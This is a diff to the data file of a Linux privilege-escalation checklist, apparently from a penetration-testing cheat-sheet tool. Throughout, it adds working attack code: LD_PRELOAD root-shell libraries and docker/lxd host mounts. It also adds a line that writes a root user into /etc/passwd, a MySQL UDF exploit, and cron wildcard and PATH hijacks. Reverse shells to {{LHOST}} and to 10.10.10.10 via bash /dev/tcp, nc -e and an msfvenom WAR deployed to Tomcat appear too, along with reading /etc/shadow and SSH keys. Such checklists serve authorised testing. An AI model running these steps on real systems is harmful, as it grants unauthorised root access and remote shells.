@@ -1,10 +1,10 @@
 checklist["linux_privesc"] = [
     {
-        chapter: "1. Situational awareness & strategy",
+        chapter: "1. Identity & users",
         checks: [
             {
-                title: "Initial awareness",
-                description: "Find out who you are, your groups and whether you may use sudo.",
+                title: "Current user & groups",
+                description: "Your user, groups and sudo access, plus the other local users.",
                 code: `# 1. Who am I: user, groups and hostname
 id
 whoami
@@ -23,9 +23,244 @@ for user in $(cat /etc/passwd | awk -F: '$3 >= 1000 {print $1}'); do echo "### G
 `,
                 code_language: synt_bash,
             },
+        ]
+    },
+    {
+        chapter: "2. Privileges: sudo",
+        checks: [
             {
-                title: "Network information",
-                description: "Interfaces, routes, neighbours and listening ports.",
+                title: "Sudo rights & version",
+                description: "Sudo rights, recent sudo usage and the sudo version (CVEs).",
+                code: `# 1. What may you run with sudo? Check each binary on GTFOBins
+sudo -l
+
+# 2. Recent sudo usage (needs read access to auth.log)
+cat /var/log/auth.log | grep sudo
+
+# 3. Sudo version - check for CVEs (e.g. CVE-2021-3156)
+sudo -V`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Sudoers files",
+                description: "Read the sudoers rules and options such as env_keep.",
+                code: `# 1. Sudoers file (usually needs root)
+cat /etc/sudoers
+
+# 2. Custom rules in /etc/sudoers.d/
+find /etc/sudoers.d/ -type f -exec cat {} \\; 2>/dev/null`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Sudo binary abuse",
+                description: "Escalate through a binary or script you may run with sudo.",
+                code: `# 1. Look the binary up on GTFOBins (Sudo section)
+https://gtfobins.org/
+                
+# 2. Custom binary or script? Check for:
+# - Vulnerable versions (incl. imported libraries)
+# - Shell escapes (editor, pager, ...)
+# - Calls to other programs (strace/ltrace)
+# - Whether you can:
+#   - Overwrite the binary
+#   - Write to its directory
+#   - Load a malicious config (e.g. needrestart loads a Perl config)`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Sudo LD_PRELOAD",
+                description: "env_keep+=LD_PRELOAD: load your own library as root through sudo.",
+                code: `# Requirements:
+# - env_keep+=LD_PRELOAD in sudoers
+# - You may run at least one command with sudo
+# - Real UID equals effective UID (else LD_PRELOAD is ignored)
+
+# 1. Check for env_keep+=LD_PRELOAD
+sudo -l | grep "LD_PRELOAD"
+
+# OPTION 1: library that spawns a root shell
+
+# --- START --- #
+cat > /tmp/preload.c << EOF
+#include <stdio.h>
+#include <sys/types.h>
+#include <stdlib.h>
+void _init() {
+  unsetenv("LD_PRELOAD");
+  setgid(0);
+  setuid(0);
+  system("/bin/bash -p");
+}
+EOF
+# --- END --- #
+# Compile it:
+gcc -fPIC -shared -nostartfiles -o /tmp/preload.so /tmp/preload.c
+
+# Run an allowed sudo command with the library:
+sudo LD_PRELOAD=/tmp/preload.so <allowed_command>
+
+# OPTION 2: library that creates a SUID bash
+# --- START --- #
+cat > /tmp/preload.c << EOF
+#include <stdio.h>
+#include <sys/types.h>
+#include <stdlib.h>
+void _init() {
+  unsetenv("LD_PRELOAD");
+  system("cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash");
+}
+EOF
+# --- END --- #
+# Compile it:
+gcc -fPIC -shared -nostartfiles -o /tmp/preload.so /tmp/preload.c
+
+# Run an allowed sudo command with the library:
+sudo LD_PRELOAD=/tmp/preload.so <allowed_command>
+/tmp/rootbash -p
+`,
+                code_language: synt_bash,
+            },
+        ]
+    },
+    {
+        chapter: "3. Group memberships",
+        checks: [
+            {
+                title: "Group enumeration",
+                description: "Your groups and the files owned by interesting groups.",
+                code: `# 1. Check your current groups
+id
+groups
+
+# 2. Files owned by interesting groups
+find / -group docker -ls 2>/dev/null
+find / -group sudo -ls 2>/dev/null
+find / -group admin -ls 2>/dev/null
+find / -group adm -ls 2>/dev/null
+find / -group shadow -ls 2>/dev/null
+find / -group lxd -ls 2>/dev/null
+
+# 3. Files owned by your groups
+for group in $(groups); do echo "Files for group $group:"; find / -group $group 2>/dev/null | grep -v "^/proc\\|^/sys\\|^/run"; done
+
+# 4. Executable files owned by your groups
+for group in $(groups); do find / -type f -group $group -perm -u=x 2>/dev/null | grep -v "^/proc\\|^/sys"; done
+
+# 5. Permissions of the account files
+stat /etc/passwd /etc/shadow /etc/group
+`,
+                code_language: synt_bash,
+            },
+            {
+                title: "docker group",
+                description: "Mount the host filesystem in a container and become root.",
+                code: `# 1. Mount the host / in a container and chroot into it
+docker run -v /:/mnt -it alpine chroot /mnt sh
+# Note: you are now root on the host filesystem
+
+# 2. Alternative: privileged container in the host PID namespace
+docker run -it --privileged --pid=host alpine nsenter -t 1 -m -u -n -i sh`,
+                code_language: synt_bash,
+            },
+            {
+                title: "lxd/lxc group",
+                description: "Start a privileged container with the host / mounted.",
+                code: `# 1. Attacker machine: build an Alpine image
+git clone https://github.com/saghul/lxd-alpine-builder.git
+cd lxd-alpine-builder
+./build-alpine
+
+# 2. Transfer alpine-*.tar.gz to the target
+# 3. Target: start a privileged container with / at /mnt/root
+lxc image import ./alpine-*.tar.gz --alias myimage
+lxc init myimage privesc -c security.privileged=true
+lxc config device add privesc mydevice disk source=/ path=/mnt/root recursive=true
+lxc start privesc
+lxc exec privesc /bin/sh
+cd /mnt/root`,
+                code_language: synt_bash,
+            },
+            {
+                title: "disk group",
+                description: "Raw disk access: read any file with debugfs.",
+                code: `# Reference:
+# https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/interesting-groups-linux-pe/index.html?highlight=disk%20group#disk-group
+                
+# 1. List disks and partitions
+df -h
+lsblk
+                
+# 2. Open the partition holding '/' with debugfs
+debugfs /dev/sda1
+
+# 3. Browse and read any file inside debugfs
+debugfs: cd /root
+debugfs: ls
+debugfs: cat /root/.ssh/id_rsa
+debugfs: cat /etc/shadow`,
+                code_language: synt_bash,
+            },
+            {
+                title: "video group",
+                description: "Capture the screen through the framebuffer.",
+                code: `# 1. Dump the framebuffer (current screen content)
+cat /dev/fb0 > /tmp/screen.raw
+
+# 2. Open screen.raw in GIMP as raw image data (use the size from step 3)
+
+# 3. Screen resolution
+cat /sys/class/graphics/fb*/virtual_size`,
+                code_language: synt_bash,
+            },
+            {
+                title: "adm group",
+                description: "Read the system logs and search them for credentials.",
+                code: `# 1. Grep readable logs for credentials
+find /var/log -type f -readable -exec grep -i -E "password|pass|pwd|user|login" {} \\;
+
+# 2. Sudo activity in the auth log
+grep -i "sudo" /var/log/auth.log`,
+                code_language: synt_bash,
+            },
+            {
+                title: "shadow group",
+                description: "Read /etc/shadow and crack the hashes offline.",
+                code: `# 1. Read the hashes and crack them offline
+cat /etc/shadow
+
+# 2. Generate an MD5-crypt hash for a password you choose
+openssl passwd -1 -salt xyz newpassword
+
+# 2a. If /etc/passwd is writable: add root user tempUserG (once)
+grep -q '^tempUserG:' /etc/passwd || echo "tempUserG:$(openssl passwd -1 DiffPword951):0:0::/root:/bin/bash" >> /etc/passwd
+
+# 3. Or add a user with that hash / replace root's hash`,
+                code_language: synt_bash,
+            },
+        ]
+    },
+    {
+        chapter: "4. System & network",
+        checks: [
+            {
+                title: "OS & kernel version",
+                description: "Kernel, distribution and architecture - decides which exploits fit.",
+                code: `# 1. Kernel version and architecture
+uname -a
+
+# 2. Detailed kernel version (incl. compiler)
+cat /proc/version
+
+# 3. Distribution and release
+cat /etc/os-release
+
+# 4. CPU architecture (32/64-bit) - compile exploits to match
+lscpu`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Network & listening ports",
+                description: "Interfaces, routes, neighbours, listening ports and firewall rules.",
                 code: `# 1. Interfaces & IP addresses (multiple NICs = pivot opportunity)
 ifconfig
 ip a
@@ -46,24 +281,8 @@ cat /etc/iptables/rules.v4`,
                 code_language: synt_bash,
             },
             {
-                title: "Kernel & OS Information",
-                description: "Kernel, distribution and architecture - needed to pick exploits.",
-                code: `# 1. Kernel version and architecture
-uname -a
-
-# 2. Detailed kernel version (incl. compiler)
-cat /proc/version
-
-# 3. Distribution and release
-cat /etc/os-release
-
-# 4. CPU architecture (32/64-bit) - compile exploits to match
-lscpu`,
-                code_language: synt_bash,
-            },
-            {
-                title: "Process enumeration",
-                description: "Find root processes and the files they execute.",
+                title: "Root processes",
+                description: "Processes running as root and the files they execute.",
                 code: `# 1. Check processes running as root
 ps aux | grep "^root"
 
@@ -84,9 +303,14 @@ watch -n 1 "ps aux | grep root"
 `,
                 code_language: synt_bash,
             },
+        ]
+    },
+    {
+        chapter: "5. Automated enumeration",
+        checks: [
             {
-                title: "Essential enumeration scripts",
-                description: "Automated enumeration scripts that highlight privesc vectors.",
+                title: "Enumeration scripts",
+                description: "linpeas, LinEnum, lse and exploit suggesters - save the output.",
                 code: `# 1. linpeas (-e = extra checks; red/yellow = likely privesc vector)
 ./linpeas_fat.sh -e
 
@@ -109,8 +333,8 @@ watch -n 1 "ps aux | grep root"
                 code_language: synt_bash,
             },
             {
-                title: "Advanced Process Monitoring",
-                description: "Catch privileged activity: filtered pspy, file changes, new listeners.",
+                title: "Process & file monitoring",
+                description: "Catch root activity: filtered pspy, file changes and new listeners.",
                 code: `# 1. Filter pspy for root/UID 0 and interesting keywords
 ./pspy64 | grep -E "(uid=0|root|admin|shadow|cron)"
 
@@ -124,11 +348,11 @@ watch -n 1 "netstat -tulpn | grep LISTEN"`,
         ]
     },
     {
-        chapter: "2. Password mining & credential hunting",
+        chapter: "6. Credential hunting",
         checks: [
             {
-                title: "Search for sensitive filenames, keywords and extensions",
-                description: "Grep for hard-coded credentials and find files that typically hold secrets.",
+                title: "Credential grep & secret files",
+                description: "Grep for hard-coded credentials and find key, config and backup files.",
                 code: `# 1. Grep for credentials from the current directory (also reports .git dirs)
 find ./ -type d -name .git 2>/dev/null -printf '.git directory found in "%h"\\\\n'; grep -rEniI --color=always --exclude-dir={.git,node_modules,vendor,dist,build,.venv,venv,__pycache__,.idea} --exclude={'*.min.js','*.map','*.lock','*.svg'} '(password|passwd|pwd|passphrase|db_(host|name|user|pass|port)|conn(ection)?(_?string)?|secret[_-]?access[_-]?key|access[_-]?key([_-]?id)?|api[_-]?key|app[_-]?key|secret[_-]?key|encryption[_-]?key|signing[_-]?(secret|key)|client[_-]?secret|private[_-]?key|auth[_-]?token|access[_-]?token|refresh[_-]?token|bearer|secret|token|credentials?|auth|username|login)([^[:alnum:][:space:]]?[[:space:]]*[:=]|[^[:alnum:][:space:]][[:space:]]*,)|[a-z][a-z0-9+.-]*://[^/[:space:]]+:[^@[:space:]]+@' ./ 2>/dev/null | cut -c1-200
 
@@ -142,8 +366,8 @@ find / \\( -path '/snap' -o -path '/snap/*' -o -path '/usr/bin' -o -path '/usr/b
                 code_language: synt_bash,
             },
             {
-                title: "File & Directory Enumeration",
-                description: "Spot home and app directories with content, shell history and unusual mounts.",
+                title: "Home & app directories",
+                description: "Content of home, /opt and web dirs, readable shell history and mounts.",
                 code: `# 1. Files per home dir, /opt, /var/www + readable shell history
 printf '\\033[1m===== Files & Directories =====\\033[0m\\n'; { awk -F: '{print $6; print $6"/Documents"; print $6"/Downloads"; print $6"/Desktop"}' /etc/passwd; echo /opt; echo /var/www/html; } | sort -u | while read -r p; do case "$p" in /|/dev|/proc|/run|/run/*|/bin|/sbin|/usr/bin|/usr/sbin|/var/log|/var/log/*|/var/backups|/var/backups/*|/var/lib|/var/lib/*|/nonexistent*) continue;; esac; [ -d "$p" ]||continue; f=$(find "$p" -type f 2>/dev/null|wc -l); d=$(find "$p" -mindepth 1 -type d 2>/dev/null|wc -l); if [ $((f+d)) -gt 0 ]; then printf '\\033[32m[+] %s files and %s directories found on path: %s\\033[0m\\n' "$f" "$d" "$p"; else printf '\\033[31m[-] %s files and %s directories found on path: %s\\033[0m\\n' "$f" "$d" "$p"; fi; done; printf '\\n\\033[1m===== User File Content =====\\033[0m\\n'; awk -F: '{print $6}' /etc/passwd|sort -u|while read -r h; do case "$h" in /|/dev|/proc|/run|/run/*|/bin|/sbin|/usr/bin|/usr/sbin|/var/log|/var/log/*|/var/backups|/var/backups/*|/var/lib|/var/lib/*|/nonexistent*) continue;; esac; for f in .bashrc .profile .bash_history; do [ -s "$h/$f" ]&&[ -r "$h/$f" ]&&printf '\\033[32m[+] %s lines of content in: %s/%s\\033[0m\\n' "$(wc -l <"$h/$f" 2>/dev/null)" "$h" "$f"; done; done
 
@@ -152,8 +376,8 @@ df -h | grep -v "tmpfs\\|proc\\|sysfs\\|devtmpfs\\|cgroup"`,
                 code_language: synt_bash,
             },
             {
-                title: "Mail Content",
-                description: "Read the mailbox of the current user - mails often contain credentials.",
+                title: "Mailbox",
+                description: "Read your mailbox - mails often contain credentials.",
                 code: `# 1. Read your mailbox - a must when SMTP (port 25) runs
 cat /var/mail/$(whoami)
 cat /var/spool/mail/$(whoami)`,
@@ -161,7 +385,7 @@ cat /var/spool/mail/$(whoami)`,
                 synt_bash,
             },
             {
-                title: "Unix sockets - find & read",
+                title: "Unix sockets",
                 description: "Find and read non-default Unix sockets. Run: python3 script.py [--list-only | <socket>]",
                 code: `#!/usr/bin/env python3
 """Find non-default Unix sockets, pick one, read it (incl. SCM_RIGHTS FDs)."""
@@ -341,111 +565,355 @@ if __name__ == "__main__":
         ]
     },
     {
-        chapter: "3. Sudo exploitation",
-        checks:
-            [
-                {
-                    title: "Sudo enumeration",
-                    description: "Sudo rights, recent sudo usage and the sudo version.",
-                    code: `# 1. What may you run with sudo? Check each binary on GTFOBins
-sudo -l
+        chapter: "7. Services",
+        checks: [
+            {
+                title: "Listening services",
+                description: "Listening ports and their processes - local-only services are worth a look.",
+                code: `# 1. Listening TCP ports with process names
+netstat -ntlp
 
-# 2. Recent sudo usage (needs read access to auth.log)
-cat /var/log/auth.log | grep sudo
-
-# 3. Sudo version - check for CVEs (e.g. CVE-2021-3156)
-sudo -V`,
-                    code_language: synt_bash,
-                },
-                {
-                    title: "Abusing a sudo binary",
-                    description: "Escalate via a binary you may run with sudo.",
-                    code: `# 1. Look the binary up on GTFOBins (Sudo section)
-https://gtfobins.org/
-                
-# 2. Custom binary or script? Check for:
-# - Vulnerable versions (incl. imported libraries)
-# - Shell escapes (editor, pager, ...)
-# - Calls to other programs (strace/ltrace)
-# - Whether you can:
-#   - Overwrite the binary
-#   - Write to its directory
-#   - Load a malicious config (e.g. needrestart loads a Perl config)`,
-                    code_language: synt_bash,
-                },
-                {
-                    title: "SUDO configuration analysis",
-                    description: "Read the sudoers rules and options (e.g. env_keep).",
-                    code: `# 1. Sudoers file (usually needs root)
-cat /etc/sudoers
-
-# 2. Custom rules in /etc/sudoers.d/
-find /etc/sudoers.d/ -type f -exec cat {} \\; 2>/dev/null`,
-                    code_language: synt_bash,
-                },
-                {
-                    title: "LD_PRELOAD Exploitation",
-                    description: "Abuse env_keep+=LD_PRELOAD to load your library as root.",
-                    code: `# Requirements:
-# - env_keep+=LD_PRELOAD in sudoers
-# - You may run at least one command with sudo
-# - Real UID equals effective UID (else LD_PRELOAD is ignored)
-
-# 1. Check for env_keep+=LD_PRELOAD
-sudo -l | grep "LD_PRELOAD"
-
-# OPTION 1: library that spawns a root shell
-
-# --- START --- #
-cat > /tmp/preload.c << EOF
-#include <stdio.h>
-#include <sys/types.h>
-#include <stdlib.h>
-void _init() {
-  unsetenv("LD_PRELOAD");
-  setgid(0);
-  setuid(0);
-  system("/bin/bash -p");
-}
-EOF
-# --- END --- #
-# Compile it:
-gcc -fPIC -shared -nostartfiles -o /tmp/preload.so /tmp/preload.c
-
-# Run an allowed sudo command with the library:
-sudo LD_PRELOAD=/tmp/preload.so <allowed_command>
-
-# OPTION 2: library that creates a SUID bash
-# --- START --- #
-cat > /tmp/preload.c << EOF
-#include <stdio.h>
-#include <sys/types.h>
-#include <stdlib.h>
-void _init() {
-  unsetenv("LD_PRELOAD");
-  system("cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash");
-}
-EOF
-# --- END --- #
-# Compile it:
-gcc -fPIC -shared -nostartfiles -o /tmp/preload.so /tmp/preload.c
-
-# Run an allowed sudo command with the library:
-sudo LD_PRELOAD=/tmp/preload.so <allowed_command>
-/tmp/rootbash -p
+# 2. Alternative: all listening sockets
+netstat -ano | grep -i listen
 `,
-                    code_language: synt_bash,
-                },
-            ]
+                code_language: synt_bash,
+            },
+            {
+                title: "Writable startup scripts & units",
+                description: "Writable init scripts, systemd units and profile scripts; units running as root.",
+                code: `# 1. Writable init scripts and systemd units
+find /etc/init.d -writable 2>/dev/null
+find /etc/rc.d -writable 2>/dev/null
+find /etc/rc.d/init.d -writable 2>/dev/null
+find /etc/init -writable 2>/dev/null
+find /etc/systemd/system -writable 2>/dev/null
+find /usr/lib/systemd/system -writable 2>/dev/null
+
+# 2. Writable profile scripts (run at every login)
+find /etc/profile.d -writable 2>/dev/null
+find /etc/profile -writable 2>/dev/null
+find /etc/bash.bashrc -writable 2>/dev/null
+ 
+# 3. SUID files in init/rc directories
+find / -perm -u+s -type f -exec ls -la {} \\; 2>/dev/null | grep -E "\\/etc\\/(init|rc)"
+
+# 4. Service units that run as root
+grep -r "User=root\\|UID=0" /etc/systemd/system/ /usr/lib/systemd/system/ 2>/dev/null`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Writable service files",
+                description: "Writable unit files, writable files opened by root and writable PATH files.",
+                code: `# 1. Service unit files writable for you
+find /etc/systemd/system /lib/systemd/system -writable 2>/dev/null
+
+# 2. Writable files opened by root processes (lsof)
+lsof -u root | grep REG | grep -v "mem" | grep -v "txt" | grep -v "cwd" | grep -v 'kernel' | awk '{print $9}' | xargs -I{} ls -la {} 2>/dev/null | grep -v "^l" | grep "^.rw"
+
+# 3. Writable files in your PATH directories
+for p in $(echo $PATH | tr ":" " "); do find $p -writable -type f 2>/dev/null; done`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Startup script abuse",
+                description: "Abuse a writable init script, profile script or systemd directory.",
+                code: ``,
+                code_language: synt_bash,
+                command_list: [
+                    {
+                        "description": "Writable init script",
+                        "command": `# 1. Back up the original (restore it afterwards)
+cp /etc/init.d/vulnerable_script /tmp/backup
+
+# 2. Prepend a SUID bash payload, keep the original content
+cat > /etc/init.d/vulnerable_script << EOF
+#!/bin/bash
+cp /bin/bash /tmp/rootbash
+chmod +s /tmp/rootbash
+# Original script follows
+$(cat /tmp/backup)
+EOF
+
+# 3. Make it executable
+chmod +x /etc/init.d/vulnerable_script`
+                    },
+                    {
+                        "description": "Writable profile script (reverse shell)",
+                        "command": `# 1. Add a reverse shell - triggers when a user logs in
+echo 'bash -i >& /dev/tcp/{{LHOST}}/{{LPORT}} 0>&1' >> /etc/profile.d/shell.sh
+chmod +x /etc/profile.d/shell.sh`
+                    },
+                    {
+                        "description": "Malicious systemd service",
+                        "command": `# 1. Create a service (needs write access to /etc/systemd/system)
+cat > /etc/systemd/system/privesc.service << EOF
+[Unit]
+Description=Privilege Escalation Service
+
+[Service]
+Type=simple
+User=root
+ExecStart=/bin/bash -c 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash'
+Restart=no
+
+[Install]
+WantedBy=multi-user.target
+EOF
+
+# 2. Enable and start it (needs sudo rights for systemctl)
+sudo systemctl enable privesc.service
+sudo systemctl start privesc.service
+
+# 3. In the root shell (/tmp/rootbash -p): switch fully to UID/GID 0
+python -c 'import os; os.setuid(0); os.setgid(0); os.system("/bin/bash")' #You can also use python3 with the same command if its present instead`
+                    },
+                ],
+            },
+            {
+                title: "MySQL as root (UDF)",
+                description: "MySQL running as root: run commands through a UDF.",
+                code: `# 1. Check if MySQL runs as root
+ps aux | grep mysql | grep root
+
+# 2. Check MySQL version
+mysql --version
+mysqld --version
+
+# 3. Connect (credentials from configs, or root without password)
+mysql -u root -p
+
+# 4. Attacker machine: compile the UDF library
+git clone https://github.com/rapid7/metasploit-framework.git  
+cp metasploit-framework/external/source/exploits/mysql_udf/mysql_udf.c .
+gcc -g -shared -Wl,-soname,my_udf.so -o my_udf.so mysql_udf.c -fPIC
+
+# 5. Transfer my_udf.so, load it as UDF and run a command as root
+mysql> use mysql;
+mysql> create table foo(line blob);
+mysql> insert into foo values(load_file('/home/user/my_udf.so'));
+mysql> select * from foo into dumpfile '/usr/lib/mysql/plugin/my_udf.so';
+mysql> create function do_system returns integer soname 'my_udf.so';
+mysql> select do_system('cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash');
+mysql> exit
+
+# 6. Start the root shell
+/tmp/rootbash -p`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Apache as root",
+                description: "Config, modules and web files of an Apache running as root.",
+                code: `# 1. Check if Apache runs as root
+ps aux | grep apache | grep root
+
+# 2. Apache configuration (Debian / RHEL path)
+cat /etc/apache2/apache2.conf
+cat /etc/httpd/conf/httpd.conf
+
+# 3. SUID files among the Apache modules
+find /usr/lib/apache2 -perm -u+s 2>/dev/null
+find /usr/lib/httpd -perm -u+s 2>/dev/null
+
+# 4. Grep the web root for credentials
+grep -r "password\\|user\\|pass" /var/www/ 2>/dev/null`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Tomcat Manager (WAR)",
+                description: "Find Tomcat Manager credentials and deploy a WAR reverse shell.",
+                code: `# 1. Is the Tomcat Manager reachable locally?
+curl -s http://localhost:8080/manager/html | grep "username"
+
+# 2. Credentials in tomcat-users.xml
+cat /etc/tomcat*/tomcat-users.xml
+cat /usr/share/tomcat*/conf/tomcat-users.xml
+
+# 3. Create a WAR reverse shell (start a listener first)
+msfvenom -p java/jsp_shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f war > shell.war
+
+# 4. Deploy it with the found credentials
+curl -v -u 'tomcat:password' -T shell.war 'http://localhost:8080/manager/text/deploy?path=/shell&update=true'
+
+# 5. Trigger the shell
+curl http://localhost:8080/shell/`,
+                code_language: synt_bash,
+            },
+        ]
     },
     {
-        chapter: "4. SUID/SGID binaries & capabilities",
-        checks:
-            [
-                {
-                    title: "Finding SUID/ SGID binaries",
-                    description: "List SUID/SGID binaries and check the unusual ones on GTFOBins.",
-                    code: `# 1. SUID binaries (run as the owner), newest first
+        chapter: "8. Scheduled tasks: cron & timers",
+        checks: [
+            {
+                title: "Cron & timer enumeration",
+                description: "Cron jobs and systemd timers that run as root.",
+                code: `# 1. Active systemd timers (units in /etc/systemd/system/)
+systemctl list-timers
+                    
+# 2. Catch jobs as they run (pspy)
+./pspy32
+
+# 3. Your crontab and the system-wide cron files
+crontab -l
+ls -alh /var/spool/cron/
+ls -al /etc/ | grep cron
+ls -al /etc/cron*
+cat /etc/crontab
+find /etc/cron* -type f -readable 2>/dev/null
+
+# 4. Crontab of every user (usually needs root)
+for user in $(cat /etc/passwd | cut -f1 -d':'); do echo "### Crontabs for $user ####"; crontab -u $user -l 2>/dev/null; done
+
+# 5. All systemd timers and their unit files
+systemctl list-timers --all
+find /etc/systemd/system -type f -name "*.timer" -ls 2>/dev/null
+find /usr/lib/systemd/system -type f -name "*.timer" -ls 2>/dev/null
+
+# 6. Programs in /etc/crontab that are writable for you
+find $(cat /etc/crontab | grep -v "#" | grep -v "^$" | awk '{print $NF}' 2>/dev/null) -writable 2>/dev/null`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Writable cron script",
+                description: "Overwrite a script that a root cron job runs.",
+                code: `# Requirements:
+# - A cron job runs as root
+# - You can write to the script it runs
+
+# 1. Overwrite the script with a SUID bash payload
+echo '#!/bin/bash
+cp /bin/bash /tmp/rootbash
+chmod +s /tmp/rootbash' > /path/to/overwritable/script
+
+# 2. Make it executable
+chmod +x /path/to/overwritable/script
+
+# 3. Wait for the cron job, then start the root shell
+/tmp/rootbash -p
+`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Cron PATH hijack",
+                description: "Root cron job calls a program by relative name: plant it in a writable PATH dir.",
+                code: `# Requirements:
+# - A cron job runs as root
+# - It calls a program by relative name
+# - You can write to a directory in its PATH
+
+# Example (tar without full path):
+* * * * * root tar czf /tmp/backup.tar.gz /home/user/*
+
+# Exploitation:
+
+# --- START --- #
+# 1. Create the payload in the writable PATH dir (name it like the program)
+echo '#!/bin/bash
+cp /bin/bash /tmp/rootbash
+chmod +s /tmp/rootbash' > /home/user/tar
+
+# 2. Make it executable
+chmod +x /home/user/tar
+
+# 3. Wait for the cron job, then start the root shell
+/tmp/rootbash -p
+# --- END --- #
+
+`,
+                code_language: synt_bash,
+            },
+            {
+                title: "Cron wildcard injection",
+                description: "Root cron job uses a wildcard (e.g. tar *): inject options via filenames.",
+                code: ``,
+                code_language: synt_bash,
+                command_list: [
+                    {
+                        "description": "tar checkpoint - SUID bash",
+                        "command": `# Requirements:
+# - A cron job runs as root
+# - It uses a wildcard in a dir you can write to (tar czf x.tgz *)
+
+# Example of a vulnerable script:
+#!/bin/sh
+cd /home/user
+tar czf /tmp/backup.tar.gz *
+
+# Exploitation:
+# 1. Create the payload in the wildcard directory
+echo '#!/bin/bash
+cp /bin/bash /tmp/rootbash
+chmod +s /tmp/rootbash' > /home/user/runme.sh
+chmod +x /home/user/runme.sh
+
+# 2. Create files named like tar options (--checkpoint)
+touch /home/user/--checkpoint=1
+touch /home/user/--checkpoint-action=exec=sh\\ runme.sh
+
+# 3. Wait for the cron job, then start the root shell
+/tmp/rootbash -p`
+                    },
+                    {
+                        "description": "tar checkpoint - reverse shell",
+                        "command": `# 1. Reverse shell payload + checkpoint files (start a listener first)
+echo 'bash -i >& /dev/tcp/{{LHOST}}/{{LPORT}} 0>&1' > shell.sh
+chmod +x shell.sh
+touch "/home/user/--checkpoint-action=exec=sh shell.sh"
+touch /home/user/--checkpoint=1`
+                    },
+                    {
+                        "description": "Other injectable flags (tar, rsync, chown)",
+                        "command": `# tar - run a program as compressor
+touch /home/user/--use-compress-program='nc 10.10.10.10 4444 -e /bin/bash'
+
+# rsync - run a script as remote shell
+touch /home/user/-e sh\\ shell.sh
+
+# chown - copy the owner of a file you control
+touch /home/user/--reference=shell.sh`
+                    },
+                ],
+            },
+            {
+                title: "Cron runs a Git repo script",
+                description: "Push a payload to a repository whose script a root cron job runs.",
+                code: `# Requirements:
+- Write access to a Git repository via restricted git-shell
+- SSH key allowing push access
+- Root-owned cronjob executing a script from the repository
+
+# Reference:
+- PG-practice box: hunit
+
+# Description:
+A low-privileged user can push changes to a Git repository that is trusted and executed by a root cronjob. Modified scripts are executed as root, leading to privilege escalation.
+
+# Exploitation:
+# 1. Clone the repository (locally or over SSH with the key)
+git clone /within/.git/folder
+GIT_SSH_COMMAND='ssh -i git_rsa -p 43022' git clone git@192.168.204.125:/git-server
+
+# 2. Add a payload to the script root executes (e.g. backup.sh):
+cp /bin/bash /tmp/rootbash
+chmod +s /tmp/rootbash
+
+# 3. Commit and push
+GIT_SSH_COMMAND='ssh -i git_rsa -p 43022' git add .
+GIT_SSH_COMMAND='ssh -i git_rsa -p 43022' git commit -m "Modified backup.sh"
+GIT_SSH_COMMAND='ssh -i git_rsa -p 43022' git push origin HEAD
+
+# 4. Wait for the cron job, then start the root shell
+/tmp/rootbash -p`,
+                code_language: synt_bash,
+            },
+        ]
+    },
+    {
+        chapter: "9. Permissions: SUID, capabilities & NFS",
+        checks: [
+            {
+                title: "SUID/SGID binaries",
+                description: "SUID/SGID binaries, newest first, and doas.conf - check odd ones on GTFOBins.",
+                code: `# 1. SUID binaries (run as the owner), newest first
 find / -perm -4000 -type f -printf '%T+ %p\\n' 2>/dev/null | sort -r
 
 # 2. SGID binaries (run as the group), newest first
@@ -457,38 +925,64 @@ find / -perm -2000 -type f -printf '%T+ %p\\n' 2>/dev/null | sort -r
 # 4. Find doas.conf - doas is a sudo alternative (who may run what)
 # Reference: https://exploit-notes.hdks.org/exploit/linux/privilege-escalation/doas/
 find / -iname doas.conf 2> /dev/null`,
-                    code_language: synt_bash,
-                },
-                {
-                    title: "File capabilities exploitation",
-                    description: "Find binaries with capabilities such as cap_setuid and abuse them.",
-                    code: `# Note: capabilities give a binary specific root powers without SUID
-# 1. Find all binaries with capabilities
-getcap -r / 2>/dev/null
+                code_language: synt_bash,
+            },
+            {
+                title: "SUID binaries calling programs",
+                description: "Flag SUID binaries that call system()/exec or programs by relative name.",
+                code: `# 1. SUID binaries containing 'system(' (run shell commands)
+for suid in $(find / -type f -perm -4000 2>/dev/null); do strings $suid | grep -i "system(" && echo "System call found in $suid"; done
 
-# Dangerous capabilities:
-# CAP_SETUID - change UID (instant root)
-# CAP_DAC_OVERRIDE - bypass read/write/execute checks
-# CAP_DAC_READ_SEARCH - read any file
-# CAP_SYS_ADMIN - practically root
-# CAP_NET_RAW - packet sniffing
-# CAP_CHOWN - change file ownership
-# +ep = capability is active whenever the binary runs
+# 2. SUID binaries importing system/exec/fork (objdump)
+for suid in $(find / -type f -perm -4000 2>/dev/null); do objdump -T $suid 2>/dev/null | grep -E "system|exec|fork|bash" && echo "Vulnerable import in $suid"; done
 
-# 2. Exploit cap_setuid, e.g.:
-# 2a. python with cap_setuid+ep
-/usr/bin/python -c 'import os; os.setuid(0); os.system("/bin/bash")'
+# 3. SUID binaries calling programs by relative name
+for suid in $(find / -type f -perm -4000 2>/dev/null); do strings $suid | grep -E "^[a-zA-Z0-9_-]{1,30}$" | sort -u | xargs which 2>/dev/null | grep -v "^/"; done
 
-# 2b. perl with cap_setuid+ep
-/usr/bin/perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/bash";'
+# 4. All SUID binaries - investigate the non-default ones
+find / -type f -perm -4000
 
-# Note: other binaries - check GTFOBins (Capabilities) or the binary's -h`,
-                    code_language: synt_bash,
-                },
-                {
-                    title: "Shared object injection",
-                    description: "Plant a missing .so that a SUID binary loads.",
-                    code: `# Requirements:
+# Note: run strings on custom ones - look for calls without a full path`,
+                code_language: synt_bash,
+            },
+            {
+                title: "SUID PATH hijack",
+                description: "SUID binary calls a program by relative name: put your payload first in PATH.",
